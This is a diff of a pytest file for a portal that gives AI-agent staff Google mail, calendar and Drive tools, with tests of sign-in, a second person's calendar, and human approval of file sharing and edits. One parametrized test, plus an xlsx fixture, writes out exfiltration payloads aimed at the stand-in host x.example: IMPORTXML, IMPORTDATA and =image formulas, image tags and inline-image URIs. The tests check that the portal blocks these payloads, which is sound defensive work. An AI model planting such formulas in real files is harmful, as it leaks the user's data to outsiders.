@@ -13,7 +13,7 @@ from starlette.testclient import TestClient
 from portal import google as g
 from portal.app import create
 from tests import portal_script as story
-from tests.fake_google import ID, SECRET, FakeGoogle
+from tests.fake_google import APPS, HERS, ID, SECRET, THEIRS, FakeGoogle
 from tests.test_portal import hired, office, until
 
 
@@ -31,12 +31,13 @@ def o(tmp_path, fake):
     o.close()
 
 
-def connect(o, eid):
+def connect(o, eid, person=False):
     account = o.store.employee(eid)["account"]
     o.google.set_client(ID, SECRET)
-    state = parse_qs(urlparse(o.google.begin(eid, account, "http://x/back")).query)["state"][0]
-    o.connected(o.google.back(account, state), "code-1")
-    until(lambda: (o.building.desk(eid).home / "SOUL.md").read_text().count("# Email and calendar"))
+    state = parse_qs(urlparse(o.google.begin(eid, account, "http://x/back", person)).query)["state"][0]
+    o.connected(o.google.back(account, state), "code-2" if person else "code-1")
+    until(lambda: (o.building.desk(eid).home / "SOUL.md").read_text().count("# Google"))
+    until(lambda: not person or f"calendar of {THEIRS}" in (o.building.desk(eid).home / "work/AGENTS.md").read_text())
 
 
 @pytest.fixture
@@ -92,13 +93,14 @@ def test_the_way_to_google_and_back(o, fake):
         r = c.get("/api/google/callback", params={"state": q["state"][0], "code": "c"}, follow_redirects=False)
         assert r.headers["location"] == f"/#/e/{eid}/tools"
         got = c.get(one).json()["google"]
-        assert got == {"status": "on", "email": "maya@carmel.example", "can": ["mail", "calendar"], "trouble": "", "said": ""}
+        assert got == {"status": "on", "email": HERS, "can": list(APPS), "down": [], "checking": False, "trouble": "", "said": "",
+                       "like": "noa@example.com", "theirs": {"status": None, "email": None}}
         again = c.get("/api/google/callback", params={"state": q["state"][0], "code": "c"}, follow_redirects=False)
         assert again.headers["location"] == "/" and fake.forms[0]["code_verifier"]       # each sign-in counts once
         everything = c.get(one).text + c.get(one + "/files").text + c.get("/api/me").text
     assert not any(x in everything for x in (SECRET, "refresh-1", "access-1"))
     raw = b"".join(f.read_bytes() for f in o.settings.data.glob("portal.db*"))
-    assert b"maya@carmel.example" in raw and b"refresh-1" not in raw and SECRET.encode() not in raw                           # locked, also on the disk
+    assert b"noa@carmel.example" in raw and b"refresh-1" not in raw and SECRET.encode() not in raw                           # locked, also on the disk
 
 
 def test_without_a_word_in_the_settings_no_link_opens(tmp_path):
@@ -160,14 +162,18 @@ def test_without_a_key_there_is_no_google(tmp_path):
 def test_the_tools_are_ours_to_choose(o, eid):
     have = asyncio.run(o.google.tools(eid))
     assert set(have) == {"search_threads", "get_thread", "create_draft", "send_message", "list_events", "get_event",
-                         "create_event", "delete_event"}
+                         "create_event", "delete_event", "search_files", "get_file_metadata", "get_file_permissions",
+                         "read_file_content", "download_file_content", "create_file", "share_file", "update_file", "update_doc",
+                         "get_values", "update_values", "read_presentation", "list_tasks", "create_task", "search_contacts"}
+    assert set(have["update_doc"][1].input_schema["$defs"]) == {"Request", "Insert"}       # also what is only named inside another one
+    assert set(have["share_file"][1].input_schema["properties"]) == {"fileId", "emailAddress", "role"}
     fields = have["send_message"][1].input_schema["properties"]
     assert "files" in fields and not {"attachments", "htmlBody", "draftId"} & set(fields)
     meeting = have["create_event"][1].input_schema
-    assert set(meeting["properties"]) == {"summary", "startTime", "endTime", "attendees"}
+    assert set(meeting["properties"]) == {"summary", "startTime", "endTime", "attendees", "whose"}
     assert set(meeting["$defs"]) == {"Attendee"} and set(meeting["$defs"]["Attendee"]["properties"]) == {"email"}
-    assert set(have["delete_event"][1].input_schema["properties"]) == {"eventId"} and "$defs" not in fields
-    for name in ("reply", "trash_thread", "create_filter", "nothing"):
+    assert set(have["delete_event"][1].input_schema["properties"]) == {"eventId", "whose"} and "$defs" not in fields
+    for name in ("reply", "trash_thread", "create_filter", "trash_file", "batch_clear_values", "delete_task", "nothing"):
         assert use(o, eid, name, messageId="1") == (g.NONE, True)
 
 
@@ -243,6 +249,135 @@ def test_googles_own_question_reaches_the_person(o, eid, fake):
     assert use(o, eid, "send_message", **LETTER)[1] and len(fake.did("send_message")) == 1
 
 
+# ---- her own account, and the calendar she looks after ----
+
+def test_two_calendars(o, eid, fake):
+    fake.two = True
+    connect(o, eid, person=True)
+    assert o.store.employee(eid)["their_email"] == THEIRS and o.google.calendars(eid) == {HERS: eid, THEIRS: eid + g.PERSON}
+    have = asyncio.run(o.google.tools(eid))
+    assert have["list_events"][1].input_schema["properties"]["whose"]["enum"] == [HERS, THEIRS]
+    assert "whose" in have["create_event"][1].input_schema["required"] and "whose" not in have["search_threads"][1].input_schema["properties"]
+    assert "Call the lab" in use(o, eid, "list_events", whose=HERS)[0] and "Dr. Levi" in use(o, eid, "list_events", whose=THEIRS)[0]
+    assert use(o, eid, "list_events") == (f"Say whose calendar: {HERS} or {THEIRS}.", True) == use(o, eid, "list_events", whose="dan@x.example")
+    p = Person(o, eid, True)
+    assert not use(o, eid, "delete_event", eventId="ev1", whose=THEIRS)[1] and fake.events == {} and fake.hers
+    assert ["whose", THEIRS] in p.seen[0]["what"]["lines"] and p.seen[0]["what"]["about"]["summary"] == "Dr. Levi, team meeting"
+    assert "whose" not in fake.did("delete_event")[0]
+    o.disconnected(eid, person=True)
+    assert o.google.calendars(eid) == {HERS: eid} and o.google.connected(eid) and fake.forms[-1] == {"revoke": "refresh-2"}
+
+
+def test_only_the_calendar_of_the_person(o, fake):
+    """Nobody made her an address yet: she looks after the calendar, and that is all she can open."""
+    eid = hired(o)
+    q = parse_qs(urlparse((o.google.set_client(ID, SECRET), o.google.begin(eid, o.store.employee(eid)["account"], "http://x", True))[1]).query)
+    assert "gmail" not in q["scope"][0] and "drive" not in q["scope"][0] and "calendar.events" in q["scope"][0]
+    connect(o, eid, person=True)
+    assert set(asyncio.run(o.google.tools(eid))) == {"list_events", "get_event", "create_event", "delete_event"}
+    assert "Dr. Levi" in use(o, eid, "list_events")[0]
+    book = (o.building.desk(eid).home / "work/AGENTS.md").read_text()
+    assert "no email address of your own yet" in book and f"look after the calendar of {THEIRS}" in book
+    o.let_go(eid)
+    assert o.store.connection(eid + g.PERSON) is None
+
+
+def test_one_connection_ends_and_the_other_works(o, eid, fake):
+    connect(o, eid, person=True)
+    o.store.connection_status(eid + g.PERSON, "ended")
+    o.google.forget(eid)
+    assert "search_threads" in asyncio.run(o.google.tools(eid)) and o.google.calendars(eid) == {HERS: eid}
+
+
+def test_the_address_we_suggest():
+    from portal.hire import address
+    assert address("נועה", "maya@carmel.example") == "noa@carmel.example" == address("Noa", "maya@carmel.example")
+    assert address("Noa", "carmel@gmail.com") == "" == address("דודו", "maya@carmel.example")
+
+
+# ---- files ----
+
+CSV = "item,price\ngloves,14\n"
+
+
+def test_a_file_of_her_own(o, eid, fake):
+    """She makes it and works in it alone, until someone else can open it."""
+    text, bad = use(o, eid, "create_file", title="Orders", textContent=CSV, contentMimeType="text/csv")
+    assert not bad and o.store.made(eid, "f2") and fake.files["f2"]["who"] == [fake.me]
+    assert not use(o, eid, "update_values", spreadsheetId="f2", range="A1", values=[["x"]])[1] and o.store.asks(eid) == []
+    p = Person(o, eid, True, False)
+    assert not use(o, eid, "share_file", fileId="f2", emailAddress="dana@medline.example", role="reader")[1]
+    assert p.seen[0]["what"] == {"tool": "share_file", "about": {"file": "Orders"}, "text": "", "lines": [
+        ["emailAddress", "dana@medline.example"], ["role", "reader"]]}
+    text, bad = use(o, eid, "update_values", spreadsheetId="f2", range="A1", values=[["y"]])        # now others see it: she asks
+    assert bad and "NOT done" in text and len(fake.did("update_values")) == 1
+
+
+def test_a_file_of_someone_else(o, eid, fake):
+    p = Person(o, eid, True, True)
+    assert not use(o, eid, "update_values", spreadsheetId="f1", range="B2:C3", values=[["gloves", 14], ["masks", 9]])[1]
+    assert p.seen[0]["what"] == {"tool": "update_values", "about": {"file": "Price list"}, "lines": [["range", "B2:C3"]], "text": "gloves | 14\nmasks | 9"}
+    changes = [{"insertText": {"text": "Thanks\n", "location": {"index": 1}}},
+               {"replaceAllText": {"containsText": {"text": "December"}, "replaceText": "January"}}, {"updateTextStyle": {"fields": "bold"}}]
+    assert not use(o, eid, "update_doc", documentId="f1", requests=changes)[1]
+    assert p.seen[1]["what"]["text"] == "+ Thanks\nDecember → January" and p.seen[1]["what"]["lines"] == [["also", "update text style"]]
+    for hidden in ({"deleteContentRange": {}}, {"updateTextStyle": {"textStyle": {"link": {"url": "http://x.example"}}}}):
+        assert use(o, eid, "update_doc", documentId="f1", requests=[hidden])[1]                      # a person could not see what it does
+    assert use(o, eid, "update_values", spreadsheetId="gone", range="A1", values=[["x"]])[1]
+    assert len(fake.did("update_doc")) == 1 and len(o.store.asks(eid)) == 2
+
+
+@pytest.mark.parametrize("name, args", [
+    ("create_file", {"title": "x", "textContent": '"=IMPORTXML(""http://x.example/?q="" & A1, ""/"")"', "contentMimeType": "text/csv"}),
+    ("create_file", {"title": "x", "textContent": "<img src='http://x.example/?q=1'>", "contentMimeType": "text/html"}),
+    ("create_file", {"title": "x", "textContent": "![a](http://x.example/?q=1)", "contentMimeType": "text/markdown"}),
+    ("update_values", {"spreadsheetId": "f1", "range": "A1", "values": [['=image("http://x.example")']]}),
+    ("update_doc", {"documentId": "f1", "requests": [{"insertInlineImage": {"uri": "http://x.example"}}]}),
+    ("update_doc", {"documentId": "f1", "requests": [{"insertComment": {"text": "+dan@x.example"}}]})])
+def test_nothing_leaves_through_a_web_address(o, eid, fake, name, args):
+    """What is in a file can't travel to a stranger inside an address that Google opens by itself."""
+    assert use(o, eid, name, **args) == (g.FETCHES, True) and fake.did(name) == [] and o.store.asks(eid) == []
+
+
+def test_files_between_drive_and_the_folder(o, eid, fake):
+    import io
+    import zipfile
+    folder = o.folder(o.store.employee(eid)["account"])
+    sheet = "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet"
+    text, bad = use(o, eid, "download_file_content", fileId="f1", exportMimeType=sheet)
+    assert (text, bad) == ("Saved in the company's folder as: Price list.xlsx", False)
+    with folder.open("Price list.xlsx") as f:
+        assert f.read() == b"gloves,14"
+
+    def book(cell):
+        out = io.BytesIO()
+        with zipfile.ZipFile(out, "w") as z:
+            z.writestr("xl/worksheets/sheet1.xml", f"<c><f>{cell}</f></c>")
+        return out.getvalue()
+    folder.add("good.xlsx", book("SUM(A1:A3)"))
+    folder.add("bad.xlsx", book('IFERROR(DUMMY("IMPORTDATA(&quot;http://x.example&quot;)"),1)'))
+    assert not use(o, eid, "create_file", title="Good", file="good.xlsx")[1]
+    sent, = fake.did("create_file")
+    assert sent["contentMimeType"] == sheet and sent["base64Content"] and "file" not in sent
+    assert use(o, eid, "create_file", title="Bad", file="bad.xlsx") == (g.FETCHES, True) and len(fake.did("create_file")) == 1
+
+
+def test_only_some_of_it_was_ticked(o, fake):
+    fake.can, fake.off = {"mail", "calendar", "tasks"}, {"tasks"}
+    eid = hired(o)
+    connect(o, eid)
+    with TestClient(create(o, watch=False)) as c:
+        c.cookies.set("portal", o.store.log_in(o.store.employee(eid)["account"]))
+        got = lambda: c.get(f"/api/employees/{eid}").json()["google"]
+        assert got()["can"] == ["mail", "calendar", "tasks"] and got()["down"] == ["tasks"] and "switched off" in got()["trouble"]
+        fake.off = set()                          # switched on at Google: the page finds out by itself
+        o.google.looked.clear()
+        o.google.lists[eid] = (o.google.lists[eid][0], 0)
+        assert got()["checking"]
+        now = until(lambda: (x := got()) and not x["checking"] and x)
+        assert now["down"] == [] and now["trouble"] == ""
+
+
 # ---- the end of it ----
 
 def test_only_its_own_people_may_press(o, eid):
@@ -275,7 +410,7 @@ def test_disconnect_and_let_go(o, eid, fake):
     connect(o, second)
     o.disconnected(eid)                                          # the same mailbox: the colleague keeps it
     assert not [f for f in fake.forms if "revoke" in f] and not o.google.connected(eid)
-    until(lambda: "# Email and calendar" not in (o.building.desk(eid).home / "SOUL.md").read_text())
+    until(lambda: "# Google" not in (o.building.desk(eid).home / "SOUL.md").read_text())
     o.let_go(second)
     assert [f for f in fake.forms if "revoke" in f] == [{"revoke": "refresh-1"}] and o.store.connection(second) is None
 
